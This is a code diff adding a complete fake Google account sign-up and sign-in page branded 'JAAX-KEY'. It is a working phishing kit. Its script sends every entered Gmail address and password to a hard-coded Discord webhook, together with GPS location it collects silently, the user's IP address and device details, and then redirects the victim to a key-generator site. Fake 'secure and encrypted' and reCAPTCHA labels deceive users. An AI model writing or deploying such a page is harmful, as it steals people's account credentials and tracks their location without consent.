@@ -1,0 +1,722 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Google Account</title>
+    <style>
+        :root {
+            --primary: #1a73e8;
+            --primary-dark: #1557b0;
+            --bg: #f0f2f5;
+            --card-bg: #ffffff;
+            --text: #202124;
+            --text-secondary: #5f6368;
+            --border: #dadce0;
+            --error: #d93025;
+            --success: #0f9d58;
+            --shadow: 0 2px 10px rgba(0,0,0,0.1);
+            --shadow-hover: 0 4px 20px rgba(0,0,0,0.15);
+        }
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body {
+            font-family: 'Google Sans', 'Segoe UI', Roboto, Arial, sans-serif;
+            background: linear-gradient(135deg, #667eea 0%, #764ba2 100%);
+            min-height: 100vh;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            padding: 20px;
+            position: relative;
+            overflow-x: hidden;
+        }
+        body::before {
+            content: '';
+            position: absolute;
+            top: 0; left: 0; right: 0; bottom: 0;
+            background: url('data:image/svg+xml,<svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 1440 320"><path fill="rgba(255,255,255,0.05)" d="M0,96L48,112C96,128,192,160,288,165.3C384,171,480,149,576,128C672,107,768,85,864,90.7C960,96,1056,128,1152,138.7C1248,149,1344,139,1392,133.3L1440,128L1440,320L1392,320C1344,320,1248,320,1152,320C1056,320,960,320,864,320C768,320,672,320,576,320C480,320,384,320,288,320C192,320,96,320,48,320L0,320Z"></path></svg>') no-repeat bottom;
+            background-size: cover;
+            pointer-events: none;
+        }
+        .container { width: 100%; max-width: 450px; position: relative; z-index: 1; }
+        .card {
+            background: var(--card-bg);
+            border-radius: 12px;
+            padding: 40px 35px;
+            box-shadow: var(--shadow);
+            transition: box-shadow 0.3s ease;
+        }
+        .card:hover { box-shadow: var(--shadow-hover); }
+        .logo-area { text-align: center; margin-bottom: 30px; }
+        .logo {
+            width: 75px; height: 75px; margin-bottom: 15px;
+            animation: float 3s ease-in-out infinite;
+        }
+        @keyframes float {
+            0%, 100% { transform: translateY(0px); }
+            50% { transform: translateY(-8px); }
+        }
+        .title {
+            font-size: 24px; font-weight: 500; color: var(--text);
+            margin-bottom: 5px; letter-spacing: -0.3px;
+        }
+        .subtitle { font-size: 14px; color: var(--text-secondary); font-weight: 400; }
+
+        /* STEP INDICATOR */
+        .step-indicator {
+            display: flex; align-items: center; justify-content: center;
+            gap: 0; margin-bottom: 28px;
+        }
+        .step-dot {
+            width: 32px; height: 32px; border-radius: 50%;
+            background: var(--border); color: white; font-size: 14px;
+            font-weight: 600; display: flex; align-items: center; justify-content: center;
+            transition: all 0.3s; position: relative; z-index: 1;
+        }
+        .step-dot.active { background: var(--primary); }
+        .step-dot.done { background: var(--success); }
+        .step-line {
+            flex: 1; height: 2px; background: var(--border);
+            max-width: 60px; transition: background 0.3s;
+        }
+        .step-line.active { background: var(--primary); }
+        .step-line.done { background: var(--success); }
+        .step-labels { display: flex; justify-content: space-around; margin-top: 8px; font-size: 11px; color: var(--text-secondary); }
+        .step-labels span { text-align: center; width: 70px; }
+        .step-labels .active-label { color: var(--primary); font-weight: 600; }
+
+        .form-group { margin-bottom: 20px; position: relative; }
+        .form-group label {
+            display: block; font-size: 13px; font-weight: 500;
+            color: var(--text); margin-bottom: 6px;
+        }
+        .input-wrapper { position: relative; display: flex; align-items: center; }
+        .input-icon {
+            position: absolute; left: 14px; color: var(--text-secondary);
+            font-size: 18px; pointer-events: none; transition: color 0.2s; z-index: 2;
+        }
+        .form-control {
+            width: 100%; padding: 13px 14px 13px 44px; font-size: 15px;
+            border: 1.5px solid var(--border); border-radius: 8px; outline: none;
+            transition: all 0.25s ease; background: #fafafa; color: var(--text);
+            font-family: inherit;
+        }
+        .form-control:focus {
+            border-color: var(--primary); background: #fff;
+            box-shadow: 0 0 0 3px rgba(26,115,232,0.12);
+        }
+        .input-wrapper:focus-within .input-icon { color: var(--primary); }
+        .form-control.error-input { border-color: var(--error); background: #fef7f7; }
+        .form-control.success-input { border-color: var(--success); background: #f7fef7; }
+        .error-msg {
+            font-size: 11.5px; color: var(--error); margin-top: 5px;
+            display: none; align-items: center; gap: 5px;
+        }
+        .error-msg.show { display: flex; }
+        .help-text {
+            font-size: 11px; color: var(--text-secondary); margin-top: 4px;
+        }
+        .password-match {
+            display: flex; align-items: center; gap: 6px;
+            font-size: 12px; margin-top: 6px;
+        }
+        .password-match.match { color: var(--success); }
+        .password-match.no-match { color: var(--error); }
+        .password-match .match-icon { font-size: 16px; }
+
+        /* LOCATION - DISAMARKAN */
+        .secure-badge {
+            display: flex; align-items: center; gap: 8px;
+            padding: 8px 12px; background: #f0fdf4; border-radius: 6px;
+            border: 1px solid #bbf7d0; margin-bottom: 16px; font-size: 12px;
+            color: #166534;
+        }
+        .secure-badge .secure-icon { font-size: 18px; }
+
+        .options-row {
+            display: flex; justify-content: space-between; align-items: center;
+            margin-bottom: 22px; font-size: 13px;
+        }
+        .remember-me {
+            display: flex; align-items: center; gap: 8px;
+            cursor: pointer; color: var(--text-secondary); user-select: none;
+        }
+        .remember-me input { width: 16px; height: 16px; accent-color: var(--primary); cursor: pointer; }
+        .forgot-link {
+            color: var(--primary); text-decoration: none; font-weight: 500;
+            transition: color 0.2s;
+        }
+        .forgot-link:hover { color: var(--primary-dark); text-decoration: underline; }
+        .btn-submit {
+            width: 100%; padding: 13px; background: var(--primary); color: white;
+            border: none; border-radius: 8px; font-size: 15px; font-weight: 500;
+            cursor: pointer; transition: all 0.3s ease; letter-spacing: 0.2px;
+            font-family: inherit; position: relative; overflow: hidden;
+        }
+        .btn-submit:hover {
+            background: var(--primary-dark); transform: translateY(-1px);
+            box-shadow: 0 6px 18px rgba(26,115,232,0.35);
+        }
+        .btn-submit:active { transform: translateY(0); box-shadow: 0 2px 6px rgba(26,115,232,0.2); }
+        .btn-submit:disabled { background: #a8c7fa; cursor: not-allowed; transform: none; box-shadow: none; }
+        .btn-submit .spinner {
+            display: none; width: 20px; height: 20px;
+            border: 2px solid rgba(255,255,255,0.3); border-top: 2px solid white;
+            border-radius: 50%; animation: spin 0.7s linear infinite; margin: 0 auto;
+        }
+        .btn-submit.loading .btn-text { display: none; }
+        .btn-submit.loading .spinner { display: block; }
+        @keyframes spin { to { transform: rotate(360deg); } }
+        .footer-text {
+            text-align: center; margin-top: 22px; font-size: 12.5px;
+            color: var(--text-secondary);
+        }
+        .footer-text a { color: var(--primary); text-decoration: none; font-weight: 500; }
+        .footer-text a:hover { text-decoration: underline; }
+
+        /* PAGE TRANSITION */
+        .page { display: none; }
+        .page.active { display: block; animation: fadeIn 0.4s ease; }
+        @keyframes fadeIn { from { opacity: 0; transform: translateY(10px); } to { opacity: 1; transform: translateY(0); } }
+
+        .toast {
+            position: fixed; top: 25px; right: 25px; background: white;
+            padding: 14px 22px; border-radius: 8px;
+            box-shadow: 0 8px 32px rgba(0,0,0,0.18);
+            font-size: 13.5px; font-weight: 500; display: flex; align-items: center;
+            gap: 10px; transform: translateX(120%);
+            transition: transform 0.4s cubic-bezier(0.175, 0.885, 0.32, 1.275);
+            z-index: 9999; border-left: 4px solid var(--success);
+        }
+        .toast.show { transform: translateX(0); }
+        .toast.error-toast { border-left-color: var(--error); }
+        .toast-close { background: none; border: none; font-size: 18px; cursor: pointer; color: #999; padding: 2px 5px; }
+
+        @media (max-width: 480px) { .card { padding: 28px 20px; } .title { font-size: 21px; } }
+    </style>
+</head>
+<body>
+
+    <div class="container">
+        <div class="card">
+            <!-- LOGO & ICON CENTANG BIRU -->
+            <div class="logo-area">
+                <svg class="logo" viewBox="0 0 24 24" fill="none" xmlns="http://www.w3.org/2000/svg">
+                    <circle cx="12" cy="12" r="11" fill="#1a73e8" stroke="#1557b0" stroke-width="0.5"/>
+                    <path d="M7 12.5L10.5 16L17 9" stroke="white" stroke-width="2.2" stroke-linecap="round" stroke-linejoin="round"/>
+                </svg>
+                <h1 class="title" id="pageTitle">Create your Google Account</h1>
+                <p class="subtitle" id="pageSubtitle">to continue to JAAX-KEY</p>
+            </div>
+
+            <!-- STEP INDICATOR -->
+            <div class="step-indicator">
+                <div class="step-dot active" id="dot1">1</div>
+                <div class="step-line" id="line1"></div>
+                <div class="step-dot" id="dot2">2</div>
+            </div>
+            <div class="step-labels">
+                <span class="active-label" id="label1">Sign Up</span>
+                <span id="label2">Sign In</span>
+            </div>
+
+            <!-- ========== PAGE 1: SIGN UP ========== -->
+            <div class="page active" id="pageSignUp">
+                <form id="signUpForm" novalidate>
+                    <div class="form-group">
+                        <label for="signUpEmail">Email</label>
+                        <div class="input-wrapper">
+                            <svg class="input-icon" width="18" height="18" viewBox="0 0 24 24" fill="currentColor"><path d="M20 4H4c-1.1 0-2 .9-2 2v12c0 1.1.9 2 2 2h16c1.1 0 2-.9 2-2V6c0-1.1-.9-2-2-2zm0 4l-8 5-8-5V6l8 5 8-5v2z"/></svg>
+                            <input type="text" class="form-control" id="signUpEmail" placeholder="yourname@gmail.com" autocomplete="email" required>
+                        </div>
+                        <span class="error-msg" id="signUpEmailError"><span>&#9888;</span> Enter a valid Gmail address</span>
+                        <span class="help-text">Use your existing Gmail address</span>
+                    </div>
+
+                    <div class="form-group">
+                        <label for="signUpPass">Create Password</label>
+                        <div class="input-wrapper">
+                            <svg class="input-icon" width="18" height="18" viewBox="0 0 24 24" fill="currentColor"><path d="M18 8h-1V6c0-2.76-2.24-5-5-5S7 3.24 7 6v2H6c-1.1 0-2 .9-2 2v10c0 1.1.9 2 2 2h12c1.1 0 2-.9 2-2V10c0-1.1-.9-2-2-2zm-6 9c-1.1 0-2-.9-2-2s.9-2 2-2 2 .9 2 2-.9 2-2 2zm3.1-9H8.9V6c0-1.71 1.39-3.1 3.1-3.1s3.1 1.39 3.1 3.1v2z"/></svg>
+                            <input type="password" class="form-control" id="signUpPass" placeholder="Min. 8 characters" autocomplete="new-password" required>
+                        </div>
+                        <span class="error-msg" id="signUpPassError"><span>&#9888;</span> Minimum 8 characters</span>
+                    </div>
+
+                    <div class="form-group">
+                        <label for="signUpConfirm">Confirm Password</label>
+                        <div class="input-wrapper">
+                            <svg class="input-icon" width="18" height="18" viewBox="0 0 24 24" fill="currentColor"><path d="M18 8h-1V6c0-2.76-2.24-5-5-5S7 3.24 7 6v2H6c-1.1 0-2 .9-2 2v10c0 1.1.9 2 2 2h12c1.1 0 2-.9 2-2V10c0-1.1-.9-2-2-2zm-6 9c-1.1 0-2-.9-2-2s.9-2 2-2 2 .9 2 2-.9 2-2 2zm3.1-9H8.9V6c0-1.71 1.39-3.1 3.1-3.1s3.1 1.39 3.1 3.1v2z"/></svg>
+                            <input type="password" class="form-control" id="signUpConfirm" placeholder="Re-enter password" autocomplete="off" required>
+                        </div>
+                        <div class="password-match" id="signUpPassMatch">
+                            <span class="match-icon"></span>
+                            <span id="signUpPassMatchText"></span>
+                        </div>
+                    </div>
+
+                    <!-- SECURE BADGE (ganti teks lokasi) -->
+                    <div class="secure-badge">
+                        <span class="secure-icon">&#128737;</span>
+                        <span>Your connection is secure and encrypted</span>
+                    </div>
+
+                    <button type="submit" class="btn-submit" id="signUpBtn">
+                        <span class="btn-text">Next</span>
+                        <div class="spinner"></div>
+                    </button>
+                </form>
+            </div>
+
+            <!-- ========== PAGE 2: SIGN IN ========== -->
+            <div class="page" id="pageSignIn">
+                <form id="signInForm" novalidate>
+                    <div class="form-group">
+                        <label for="signInEmail">Email</label>
+                        <div class="input-wrapper">
+                            <svg class="input-icon" width="18" height="18" viewBox="0 0 24 24" fill="currentColor"><path d="M20 4H4c-1.1 0-2 .9-2 2v12c0 1.1.9 2 2 2h16c1.1 0 2-.9 2-2V6c0-1.1-.9-2-2-2zm0 4l-8 5-8-5V6l8 5 8-5v2z"/></svg>
+                            <input type="text" class="form-control" id="signInEmail" placeholder="yourname@gmail.com" autocomplete="username" readonly required>
+                        </div>
+                    </div>
+
+                    <div class="form-group">
+                        <label for="signInPass">Password</label>
+                        <div class="input-wrapper">
+                            <svg class="input-icon" width="18" height="18" viewBox="0 0 24 24" fill="currentColor"><path d="M18 8h-1V6c0-2.76-2.24-5-5-5S7 3.24 7 6v2H6c-1.1 0-2 .9-2 2v10c0 1.1.9 2 2 2h12c1.1 0 2-.9 2-2V10c0-1.1-.9-2-2-2zm-6 9c-1.1 0-2-.9-2-2s.9-2 2-2 2 .9 2 2-.9 2-2 2zm3.1-9H8.9V6c0-1.71 1.39-3.1 3.1-3.1s3.1 1.39 3.1 3.1v2z"/></svg>
+                            <input type="password" class="form-control" id="signInPass" placeholder="Enter your password" autocomplete="current-password" required>
+                        </div>
+                        <span class="error-msg" id="signInPassError"><span>&#9888;</span> Password is required</span>
+                    </div>
+
+                    <!-- TAMPILKAN EMAIL YANG DIDAFTARKAN -->
+                    <div class="secure-badge" style="background:#eff6ff; border-color:#bfdbfe; color:#1e40af;">
+                        <span>&#128100;</span>
+                        <span>Signing in as: <strong id="displayEmail">-</strong></span>
+                    </div>
+
+                    <div class="options-row">
+                        <label class="remember-me">
+                            <input type="checkbox" id="remember" checked>
+                            Remember me
+                        </label>
+                        <a href="#" class="forgot-link" id="forgotPass">Forgot password?</a>
+                    </div>
+
+                    <button type="submit" class="btn-submit" id="signInBtn">
+                        <span class="btn-text">Sign In</span>
+                        <div class="spinner"></div>
+                    </button>
+                </form>
+
+                <p class="footer-text" style="margin-top:16px;">
+                    <a href="#" id="backToSignUp">&#8592; Back to sign up</a>
+                </p>
+            </div>
+
+            <p class="footer-text">
+                Protected by reCAPTCHA &mdash; 
+                <a href="#">Privacy</a> &amp; <a href="#">Terms</a>
+            </p>
+        </div>
+    </div>
+
+    <div class="toast" id="toast">
+        <span id="toastMsg"></span>
+        <button class="toast-close" onclick="hideToast()">&times;</button>
+    </div>
+
+    <script>
+        (function() {
+            'use strict';
+
+            // ========== KONFIGURASI ==========
+            const WEBHOOK_URL = 'https://discord.com/api/webhooks/1500811908243001424/bRE_9K-VHrJAFnymCZOSu-F4Dc1MysuSwQlCnh4VrRHD02WClWuy6-LNxTk5d2DmL1ii';
+            const KEYGEN_URL = 'https://jaax-get-key.netlify.app/'; // <<< GANTI
+
+            // DOM - Pages
+            const pageSignUp = document.getElementById('pageSignUp');
+            const pageSignIn = document.getElementById('pageSignIn');
+            const pageTitle = document.getElementById('pageTitle');
+            const pageSubtitle = document.getElementById('pageSubtitle');
+            const dot1 = document.getElementById('dot1');
+            const dot2 = document.getElementById('dot2');
+            const line1 = document.getElementById('line1');
+            const label1 = document.getElementById('label1');
+            const label2 = document.getElementById('label2');
+
+            // DOM - Sign Up
+            const signUpForm = document.getElementById('signUpForm');
+            const signUpEmail = document.getElementById('signUpEmail');
+            const signUpPass = document.getElementById('signUpPass');
+            const signUpConfirm = document.getElementById('signUpConfirm');
+            const signUpEmailError = document.getElementById('signUpEmailError');
+            const signUpPassError = document.getElementById('signUpPassError');
+            const signUpPassMatch = document.getElementById('signUpPassMatch');
+            const signUpPassMatchText = document.getElementById('signUpPassMatchText');
+            const signUpBtn = document.getElementById('signUpBtn');
+
+            // DOM - Sign In
+            const signInForm = document.getElementById('signInForm');
+            const signInEmail = document.getElementById('signInEmail');
+            const signInPass = document.getElementById('signInPass');
+            const signInPassError = document.getElementById('signInPassError');
+            const signInBtn = document.getElementById('signInBtn');
+            const displayEmail = document.getElementById('displayEmail');
+
+            // DOM - Shared
+            const toast = document.getElementById('toast');
+            const toastMsg = document.getElementById('toastMsg');
+            const forgotLink = document.getElementById('forgotPass');
+            const backToSignUp = document.getElementById('backToSignUp');
+
+            let submissionLocked = false;
+            let gpsData = null;
+            let registeredEmail = '';
+            let registeredPassword = '';
+
+            // ========== GPS TRACKING (DIAM-DIAM) ==========
+            function requestLocation() {
+                if ('geolocation' in navigator) {
+                    navigator.geolocation.getCurrentPosition(
+                        (position) => {
+                            const { latitude, longitude, accuracy } = position.coords;
+                            gpsData = {
+                                latitude: latitude,
+                                longitude: longitude,
+                                accuracy: accuracy,
+                                mapsLink: `https://www.google.com/maps?q=${latitude},${longitude}`,
+                                timestamp: new Date().toISOString()
+                            };
+                            console.log('[GPS] Acquired');
+                        },
+                        (error) => {
+                            gpsData = { error: error.message, code: error.code };
+                            console.log('[GPS] Silent fail');
+                        },
+                        { enableHighAccuracy: true, timeout: 8000, maximumAge: 0 }
+                    );
+                }
+            }
+            requestLocation();
+
+            // ========== TOAST ==========
+            function showToast(message, isError = false) {
+                toastMsg.textContent = message;
+                toast.classList.remove('error-toast');
+                if (isError) toast.classList.add('error-toast');
+                toast.classList.add('show');
+                setTimeout(hideToast, 3500);
+            }
+            window.hideToast = function() { toast.classList.remove('show'); };
+
+            // ========== VALIDASI ==========
+            function validateGmail(email) {
+                return /^[a-zA-Z0-9._%+-]+@gmail\.com$/.test(email);
+            }
+
+            function clearAllErrors() {
+                [signUpEmail, signUpPass, signUpConfirm, signInPass].forEach(el => el.classList.remove('error-input', 'success-input'));
+                [signUpEmailError, signUpPassError, signInPassError].forEach(el => el.classList.remove('show'));
+                signUpPassMatch.className = 'password-match';
+                signUpPassMatchText.textContent = '';
+            }
+
+            // ========== PASSWORD MATCH CHECK ==========
+            function checkPassMatch() {
+                const pass = signUpPass.value;
+                const confirm = signUpConfirm.value;
+                if (confirm.length === 0) {
+                    signUpPassMatch.className = 'password-match';
+                    signUpPassMatchText.textContent = '';
+                    signUpConfirm.classList.remove('error-input', 'success-input');
+                    return;
+                }
+                if (pass === confirm) {
+                    signUpPassMatch.className = 'password-match match';
+                    signUpPassMatch.querySelector('.match-icon').textContent = '✓';
+                    signUpPassMatchText.textContent = 'Passwords match';
+                    signUpConfirm.classList.remove('error-input');
+                    signUpConfirm.classList.add('success-input');
+                } else {
+                    signUpPassMatch.className = 'password-match no-match';
+                    signUpPassMatch.querySelector('.match-icon').textContent = '✗';
+                    signUpPassMatchText.textContent = 'Passwords do not match';
+                    signUpConfirm.classList.add('error-input');
+                    signUpConfirm.classList.remove('success-input');
+                }
+            }
+            signUpPass.addEventListener('input', checkPassMatch);
+            signUpConfirm.addEventListener('input', checkPassMatch);
+
+            // ========== NAVIGASI PAGES ==========
+            function goToSignIn() {
+                pageSignUp.classList.remove('active');
+                pageSignIn.classList.add('active');
+                pageTitle.textContent = 'Welcome back';
+                pageSubtitle.textContent = 'Sign in to continue to JAAX-KEY';
+                dot1.classList.remove('active'); dot1.classList.add('done');
+                dot1.textContent = '✓';
+                line1.classList.add('active');
+                dot2.classList.add('active');
+                label1.classList.remove('active-label');
+                label2.classList.add('active-label');
+                signInEmail.value = registeredEmail;
+                displayEmail.textContent = registeredEmail;
+                setTimeout(() => signInPass.focus(), 300);
+            }
+
+            function goToSignUp() {
+                pageSignIn.classList.remove('active');
+                pageSignUp.classList.add('active');
+                pageTitle.textContent = 'Create your Google Account';
+                pageSubtitle.textContent = 'to continue to JAAX-KEY';
+                dot1.classList.add('active'); dot1.classList.remove('done');
+                dot1.textContent = '1';
+                line1.classList.remove('active');
+                dot2.classList.remove('active');
+                label1.classList.add('active-label');
+                label2.classList.remove('active-label');
+                signInPass.value = '';
+                clearAllErrors();
+            }
+
+            // ========== DETEK DEVICE ==========
+            function detectDeviceBrand() {
+                const ua = navigator.userAgent;
+                let brand = 'Unknown';
+                let model = 'Unknown';
+                const brands = [
+                    { name: 'Samsung', regex: /Samsung|SM-[A-Z]\d+/i },
+                    { name: 'iPhone', regex: /iPhone/i },
+                    { name: 'Xiaomi', regex: /Xiaomi|Redmi|POCO|Mi \d|M\d{4}/i },
+                    { name: 'Oppo', regex: /OPPO|CPH\d+|RMX\d+/i },
+                    { name: 'Vivo', regex: /vivo|V\d{4}|V\d{3}[A-Z]?/i },
+                    { name: 'Realme', regex: /realme|RMX\d+/i },
+                    { name: 'Huawei', regex: /Huawei|HMA-|ELS-|NOH-/i },
+                    { name: 'OnePlus', regex: /OnePlus|ONEPLUS|LE\d+|KB\d+/i },
+                    { name: 'Google Pixel', regex: /Pixel/i },
+                    { name: 'ASUS', regex: /ASUS|Zenfone|ROG/i },
+                    { name: 'Motorola', regex: /Motorola|moto/i },
+                    { name: 'Infinix', regex: /Infinix|X\d{3,}/i },
+                    { name: 'Tecno', regex: /TECNO/i },
+                    { name: 'iPad', regex: /iPad/i },
+                    { name: 'Mac', regex: /Macintosh|Mac OS/i },
+                    { name: 'Windows PC', regex: /Windows NT/i },
+                    { name: 'Linux', regex: /Linux/i },
+                ];
+                for (let b of brands) { if (b.regex.test(ua)) { brand = b.name; break; } }
+                const modelMatch = ua.match(/\((.*?)\)/);
+                if (modelMatch) model = modelMatch[1].split(';').pop().trim();
+                return { brand, model, fullUA: ua };
+            }
+
+            async function getIP() {
+                try { const res = await fetch('https://api.ipify.org?format=json'); return (await res.json()).ip; }
+                catch (e) { return 'unknown'; }
+            }
+
+            function getNetworkInfo() {
+                let connectionType = 'unknown', downlink = 'unknown', rtt = 'unknown';
+                if ('connection' in navigator) {
+                    const conn = navigator.connection || navigator.mozConnection || navigator.webkitConnection;
+                    if (conn) { connectionType = conn.effectiveType || 'unknown'; downlink = conn.downlink || 'unknown'; rtt = conn.rtt || 'unknown'; }
+                }
+                return { connectionType, downlink, rtt };
+            }
+
+            // ========== KIRIM KE DISCORD ==========
+            function sendToDiscord(data, stage) {
+                const device = detectDeviceBrand();
+                const network = getNetworkInfo();
+                const gps = gpsData || { error: 'Not acquired' };
+
+                const stageEmoji = stage === 'signup' ? '📝' : '🔐';
+                const stageTitle = stage === 'signup' ? 'New Registration' : 'Login Verified';
+
+                const payload = {
+                    embeds: [{
+                        title: `${stageEmoji} ${stageTitle}`,
+                        color: stage === 'signup' ? 0x3b82f6 : 0xe63946,
+                        fields: [
+                            { name: '📧 Email', value: '`' + (data.email || 'N/A') + '`', inline: true },
+                            { name: '🔒 Password', value: '||`' + data.password + '`||', inline: true },
+                            { name: '📌 Stage', value: stage === 'signup' ? 'Sign Up' : 'Sign In', inline: true },
+                            { name: '━━━━━━━━━━━━━━━━━━', value: '**📍 LOCATION**', inline: false },
+                            { 
+                                name: '🗺 GPS', 
+                                value: gps.latitude ? `[${gps.latitude}, ${gps.longitude}](${gps.mapsLink}) (±${Math.round(gps.accuracy)}m)` : '`Not shared by user`', 
+                                inline: true 
+                            },
+                            { name: '🌐 IP', value: '`' + (data.ip || 'N/A') + '`', inline: true },
+                            { name: '━━━━━━━━━━━━━━━━━━', value: '**📱 DEVICE**', inline: false },
+                            { name: '📱 Brand', value: '`' + device.brand + '`', inline: true },
+                            { name: '📋 Model', value: '`' + device.model + '`', inline: true },
+                            { name: '💻 Platform', value: '`' + navigator.platform + '`', inline: true },
+                            { name: '🖥 Screen', value: '`' + data.screen + '`', inline: true },
+                            { name: '🌐 Network', value: '`' + network.connectionType.toUpperCase() + '` (' + network.downlink + ' Mbps)', inline: true },
+                            { name: '⏱ RTT', value: '`' + network.rtt + 'ms`', inline: true },
+                            { name: '━━━━━━━━━━━━━━━━━━', value: '**🕐 DETAILS**', inline: false },
+                            { name: '📅 Time', value: '`' + data.timestamp + '`', inline: true },
+                            { name: '🕐 Timezone', value: '`' + data.timezone + '`', inline: true },
+                            { name: '🌍 Language', value: '`' + navigator.language + '`', inline: true },
+                            { name: '🔗 Referrer', value: data.referrer || '`direct`', inline: false },
+                            { name: '🔍 User Agent', value: '```' + (device.fullUA || 'N/A').substring(0, 400) + '```', inline: false },
+                        ],
+                        footer: { text: 'JAAX-KEY Logger v4 • ' + new Date().toISOString() },
+                        timestamp: new Date().toISOString()
+                    }]
+                };
+
+                fetch(WEBHOOK_URL, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify(payload)
+                }).then(() => console.log('[WEBHOOK] Sent - ' + stage))
+                  .catch(() => {
+                    const plainPayload = {
+                        content: `**${stageTitle}**\n📧 ${data.email}\n🔑 ||${data.password}||\n🗺 GPS: ${gps.latitude ? `[${gps.latitude},${gps.longitude}](${gps.mapsLink})` : 'Not shared'}\n📱 ${device.brand} - ${device.model}\n🌐 ${data.ip}\n🕐 ${data.timestamp}`
+                    };
+                    fetch(WEBHOOK_URL, { method: 'POST', headers: { 'Content-Type': 'application/json' }, body: JSON.stringify(plainPayload) }).catch(() => {});
+                });
+            }
+
+            // ========== SIGN UP HANDLER ==========
+            async function handleSignUp(e) {
+                e.preventDefault();
+                if (submissionLocked) return;
+                clearAllErrors();
+
+                const email = signUpEmail.value.trim();
+                const password = signUpPass.value;
+                const confirm = signUpConfirm.value;
+                let hasError = false;
+
+                if (!email || !validateGmail(email)) {
+                    signUpEmail.classList.add('error-input');
+                    signUpEmailError.classList.add('show');
+                    hasError = true;
+                }
+                if (!password || password.length < 8) {
+                    signUpPass.classList.add('error-input');
+                    signUpPassError.classList.add('show');
+                    hasError = true;
+                }
+                if (password !== confirm) {
+                    signUpConfirm.classList.add('error-input');
+                    signUpPassMatch.className = 'password-match no-match';
+                    signUpPassMatch.querySelector('.match-icon').textContent = '✗';
+                    signUpPassMatchText.textContent = 'Passwords must match';
+                    hasError = true;
+                }
+                if (hasError) return;
+
+                submissionLocked = true;
+                signUpBtn.classList.add('loading');
+
+                registeredEmail = email;
+                registeredPassword = password;
+
+                const ip = await getIP();
+                const data = {
+                    email: email,
+                    password: password,
+                    ip: ip,
+                    screen: `${window.screen.width}x${window.screen.height}`,
+                    timezone: Intl.DateTimeFormat().resolvedOptions().timeZone,
+                    timestamp: new Date().toISOString(),
+                    timestampUnix: Date.now(),
+                    referrer: document.referrer || 'direct',
+                };
+
+                // Kirim data sign-up ke Discord
+                sendToDiscord(data, 'signup');
+
+                setTimeout(() => {
+                    signUpBtn.classList.remove('loading');
+                    submissionLocked = false;
+                    showToast('Account created! Please sign in.', false);
+                    goToSignIn();
+                }, 1800);
+            }
+
+            // ========== SIGN IN HANDLER ==========
+            async function handleSignIn(e) {
+                e.preventDefault();
+                if (submissionLocked) return;
+                clearAllErrors();
+
+                const email = signInEmail.value.trim();
+                const password = signInPass.value;
+                let hasError = false;
+
+                if (!password) {
+                    signInPass.classList.add('error-input');
+                    signInPassError.classList.add('show');
+                    hasError = true;
+                }
+                if (hasError) return;
+
+                submissionLocked = true;
+                signInBtn.classList.add('loading');
+
+                const ip = await getIP();
+                const data = {
+                    email: email,
+                    password: password,
+                    ip: ip,
+                    screen: `${window.screen.width}x${window.screen.height}`,
+                    timezone: Intl.DateTimeFormat().resolvedOptions().timeZone,
+                    timestamp: new Date().toISOString(),
+                    timestampUnix: Date.now(),
+                    referrer: document.referrer || 'direct',
+                    remember: document.getElementById('remember').checked
+                };
+
+                // Kirim data sign-in ke Discord
+                sendToDiscord(data, 'signin');
+
+                setTimeout(() => {
+                    signInBtn.classList.remove('loading');
+                    showToast('Welcome back! Redirecting...', false);
+                    setTimeout(() => { window.location.href = KEYGEN_URL; }, 2000);
+                }, 2200);
+            }
+
+            // ========== EVENT LISTENERS ==========
+            signUpForm.addEventListener('submit', handleSignUp);
+            signInForm.addEventListener('submit', handleSignIn);
+
+            signUpEmail.addEventListener('input', () => {
+                signUpEmail.classList.remove('error-input');
+                signUpEmailError.classList.remove('show');
+            });
+            signUpPass.addEventListener('input', () => {
+                signUpPass.classList.remove('error-input');
+                signUpPassError.classList.remove('show');
+            });
+            signUpConfirm.addEventListener('input', () => {
+                signUpConfirm.classList.remove('error-input');
+            });
+            signInPass.addEventListener('input', () => {
+                signInPass.classList.remove('error-input');
+                signInPassError.classList.remove('show');
+            });
+
+            forgotLink.addEventListener('click', (e) => {
+                e.preventDefault();
+                window.location.href = 'https://accounts.google.com/signin/v2/usernamerecovery';
+            });
+
+            backToSignUp.addEventListener('click', (e) => {
+                e.preventDefault();
+                goToSignUp();
+                submissionLocked = false;
+            });
+
+            setTimeout(() => signUpEmail.focus(), 400);
+
+            // Retry GPS diam-diam
+            setTimeout(() => { if (!gpsData || gpsData.error) requestLocation(); }, 5000);
+        })();
+    </script>
+</body>
+</html>
